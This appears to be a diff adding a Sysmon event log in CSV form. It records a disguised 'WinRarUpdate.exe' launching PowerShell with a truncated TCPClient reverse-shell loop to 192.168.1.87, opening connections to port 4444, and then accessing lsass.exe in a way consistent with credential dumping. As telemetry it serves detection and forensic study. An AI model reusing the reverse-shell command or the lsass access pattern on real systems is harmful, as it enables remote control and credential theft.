@@ -1,0 +1,25 @@
+time,source,object,pid,detail
+10:42:41.203,Sysmon 7,bcrypt.dll,9624,signed=true
+10:42:42.913,Sysmon 7,ws2_32.dll,9624,signed=true
+10:42:53.778,Sysmon 7,ws2_32.dll,4680,signed=true
+10:42:55.803,Sysmon 7,cryptsp.dll,9624,signed=true
+10:42:56.081,Sysmon 7,wininet.dll,9624,signed=true
+10:42:56.151,Sysmon 7,winhttp.dll,9624,signed=true
+10:42:56.160,Sysmon 7,mswsock.dll,9624,signed=true
+10:42:57.910,Sysmon 1,powershell.exe,11272,"parent 9624: Command ""while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.G"
+10:42:58.918,Sysmon 3,WinRarUpdate.exe,9624,192.168.1.87:4444
+10:43:00.143,Sysmon 7,cryptsp.dll,4680,signed=true
+10:43:00.638,Sysmon 7,wininet.dll,4680,signed=true
+10:43:00.639,Sysmon 7,winhttp.dll,4680,signed=true
+10:43:00.640,Sysmon 7,mswsock.dll,4680,signed=true
+10:43:02.414,Sysmon 1,powershell.exe,9860,"parent 4680: Command ""while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.G"
+10:43:03.610,Sysmon 3,WinRarUpdate.exe,4680,192.168.1.87:4444
+10:43:03.995,Sysmon 7,bcrypt.dll,4680,signed=true
+10:43:04.535,Sysmon 7,rsaenh.dll,4680,signed=true
+10:43:04.536,Sysmon 7,rsaenh.dll,9624,signed=true
+10:43:05.334,Sysmon 7,psapi.dll,9624,signed=true
+10:43:12.369,Sysmon 7,netapi32.dll,9624,signed=true
+10:46:16.727,Sysmon 10,lsass.exe,9624,GrantedAccess 0x1410 | dows\System32\KERNELBASE.dll+28d3e|UNKNOWN(0000018F7CCFDE4C)
+10:46:16.728,Sysmon 10,lsass.exe,9624,GrantedAccess 0x1400 | dows\System32\KERNELBASE.dll+28d3e|UNKNOWN(0000018F7CCFE216)
+10:46:16.731,Sysmon 10,lsass.exe,9624,GrantedAccess 0x1000 | dows\System32\KERNELBASE.dll+6b216|UNKNOWN(0000018F7CCF9D07)
+10:46:16.731,Sysmon 10,lsass.exe,9624,GrantedAccess 0x1400 | dows\System32\KERNELBASE.dll+28d3e|UNKNOWN(0000018F7CCFD721)
